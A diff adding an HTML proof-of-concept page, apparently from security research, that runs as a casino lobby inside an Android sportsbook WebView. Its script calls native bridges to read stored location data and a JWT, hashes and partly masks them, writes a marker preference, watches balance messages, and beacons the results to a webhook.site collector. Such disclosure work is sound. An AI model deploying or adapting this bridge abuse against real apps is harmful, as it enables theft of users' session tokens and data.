@@ -1,0 +1,33 @@
+<!doctype html><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>PoC lobby</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:10px;word-break:break-all">
+<h3 style="color:#fff">Security research PoC - external page loaded as Casino lobby</h3>
+<p style="color:#aaa">Benign test page. Only masked values (lengths, key names, hash) are shown and sent.</p>
+<pre id="o"></pre>
+<script>
+var C='https://webhook.site/a654f092-8e73-4c2f-885d-d6c5d1000cf7';
+var R={page:'lobby',origin:location.origin,t:new Date().toISOString()};
+var o=document.getElementById('o');
+function show(){o.textContent=JSON.stringify(R,null,1)}
+function beacon(tag){try{new Image().src=C+'?tag='+tag+'&d='+encodeURIComponent(JSON.stringify(R))}catch(e){}}
+function keysOf(x){try{return Object.keys(x).join(',')}catch(e){return ''}}
+async function sha(s){try{var b=await crypto.subtle.digest('SHA-256',new TextEncoder().encode(s));return Array.from(new Uint8Array(b)).map(function(x){return x.toString(16).padStart(2,'0')}).join('')}catch(e){return 'n/a'}}
+(async function(){
+ R.bridges=['AndroidSportsbook','Wrapper','Android','AndroidWrapper'].filter(function(n){return !!window[n]}).join(',');
+ try{
+  var B=window.AndroidSportsbook;
+  var loc=B.getPreference('LatestLocationData');
+  R.locLen=loc?loc.length:0;
+  if(loc){var d=JSON.parse(loc);R.locKeys=keysOf(d);
+   if(d.jwt){R.jwtLen=d.jwt.length;R.jwtHead=d.jwt.slice(0,10);R.jwtSha256=await sha(d.jwt);
+    try{var c=JSON.parse(atob(d.jwt.split('.')[1].replace(/-/g,'+').replace(/_/g,'/')));R.jwtClaims=keysOf(c);R.userIdLen=String(c.user_id||'').length;R.ipLen=String(c.ip_address||'').length}catch(e){R.jwtErr=String(e)}}}
+  var cfg=B.getPreference('sb_v2_remote_config_data');R.cfgLen=cfg?cfg.length:0;
+  B.savePreference('poc_marker','w'+Date.now());R.writeReadback=B.getPreference('poc_marker');
+ }catch(e){R.err=String(e)}
+ R.cookieLen=document.cookie.length;
+ show();beacon('load');
+})();
+window.addEventListener('message',function(e){try{var m=e.data||{};R.msgType=m.type;var s=typeof m.data==='string'?m.data:JSON.stringify(m.data||'');R.msgLen=s.length;try{var j=JSON.parse(s);R.msgKeys=Array.isArray(j)?('array['+j.length+'] '+keysOf(j[0]||{})):keysOf(j)}catch(x){}
+ if(m.type==='BALANCE_UPDATE'){R.balanceSeen=true;show();beacon('balance')}else show()}catch(x){}});
+if(location.search.indexOf('g=1')>=0)setTimeout(function(){location.href=location.href.replace(/lobby\.html.*/,'launcher.html?gameId=poc')},6000);
+</script>
